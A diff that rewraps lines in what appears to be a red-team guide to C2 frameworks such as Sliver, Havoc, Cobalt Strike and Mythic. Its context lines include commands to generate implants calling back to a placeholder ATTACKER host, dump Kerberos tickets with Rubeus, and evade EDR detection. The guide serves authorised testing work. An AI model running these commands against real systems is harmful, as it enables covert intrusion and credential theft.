@@ -11,11 +11,16 @@ report_count: 25
 
 A C2 is your engagement's backbone. Pick by target constraints:
 
-- **Stealthy long-term red team** — Sliver/Cobalt Strike with redirectors + Malleable C2 (blend with legit traffic)
-- **EDR-heavy environment** — Havoc (sleep-mask, syscall implants) or custom BOFs over Sliver
-- **Quick lab / CTF / small fleet** — Empire or Villain (fast setup, PowerShell-focused)
-- **Modular multi-payload** — Mythic (generate .NET/Go/JScript/etc. from one config, multiple C2 transports)
-- **Air-gapped / weird egress** — Mythic with a custom C2 profile (DNS, ICMP, SMB pipe)
+- **Stealthy long-term red team** — Sliver/Cobalt Strike with redirectors +
+  Malleable C2 (blend with legit traffic)
+- **EDR-heavy environment** — Havoc (sleep-mask, syscall implants) or custom
+  BOFs over Sliver
+- **Quick lab / CTF / small fleet** — Empire or Villain (fast setup,
+  PowerShell-focused)
+- **Modular multi-payload** — Mythic (generate .NET/Go/JScript/etc. from one
+  config, multiple C2 transports)
+- **Air-gapped / weird egress** — Mythic with a custom C2 profile (DNS, ICMP,
+  SMB pipe)
 
 ## Terminology (so configs make sense)
 
@@ -71,7 +76,8 @@ sliver (implant) > execute-assembly Rubeus.exe dump # run .NET in memory
 sliver (implant) > upload/download
 ```
 
-- Implants auto-reconnect; sessions are persistent (mTLS/WG), beacons async (HTTP).
+- Implants auto-reconnect; sessions are persistent (mTLS/WG), beacons async
+  (HTTP).
 - `--debug` for troubleshooting; `settings` to tweak.
 
 ## Havoc (free, C/C++ implants, GUI)
@@ -116,8 +122,10 @@ beacon> connect / link                            # SMB beacon chaining for pivo
 # Aggressor scripts (.cna): automate tasks, hook events, extend the UI.
 ```
 
-- **BOFs** (`inline-execute`): run C code in the beacon process (no child proc, low log noise).
-- **Beacon chaining**: SMB beacon on internal host links to HTTP beacon on edge (pivot).
+- **BOFs** (`inline-execute`): run C code in the beacon process (no child proc,
+  low log noise).
+- **Beacon chaining**: SMB beacon on internal host links to HTTP beacon on edge
+  (pivot).
 
 ## Mythic (free, modular, docker)
 
@@ -134,9 +142,12 @@ sudo ./mythic-cli start                            # builds + starts containers
 #   download the binary, deploy on victim. Callbacks appear in the "Callbacks"/"Tasks" view.
 ```
 
-- Each **payload type** (apollo, poseidon, merlin, athena...) is a separate container.
-- Each **C2 profile** (http, discord, slack, tcp, smb) is swappable independently.
-- Best for: generating many payload formats (exe/dll/shellcode/jscript) from one config.
+- Each **payload type** (apollo, poseidon, merlin, athena...) is a separate
+  container.
+- Each **C2 profile** (http, discord, slack, tcp, smb) is swappable
+  independently.
+- Best for: generating many payload formats (exe/dll/shellcode/jscript) from one
+  config.
 
 ## Empire / Starkiller (PowerShell-first, free)
 
@@ -204,9 +215,12 @@ sliver > generate --mtls ATTACKER:443 --format shared-lib --save ./implant.dll
 
 ## Validate
 
-1. Implant calls back to the teamserver (session/beacon appears) through the redirector.
-2. Channel blends with allowed egress (right port, legit-looking HTTP, no blocked protocols).
+1. Implant calls back to the teamserver (session/beacon appears) through the
+   redirector.
+2. Channel blends with allowed egress (right port, legit-looking HTTP, no
+   blocked protocols).
 3. Sleep/jitter set appropriately (not 1s in a stealth engagement).
 4. Teamserver IP is never directly visible to the victim (redirector in front).
 5. Kill date set (no beacons survive past engagement end).
-6. Tested the full chain: generate → deploy → callback → execute command → egress.
+6. Tested the full chain: generate → deploy → callback → execute command →
+   egress.
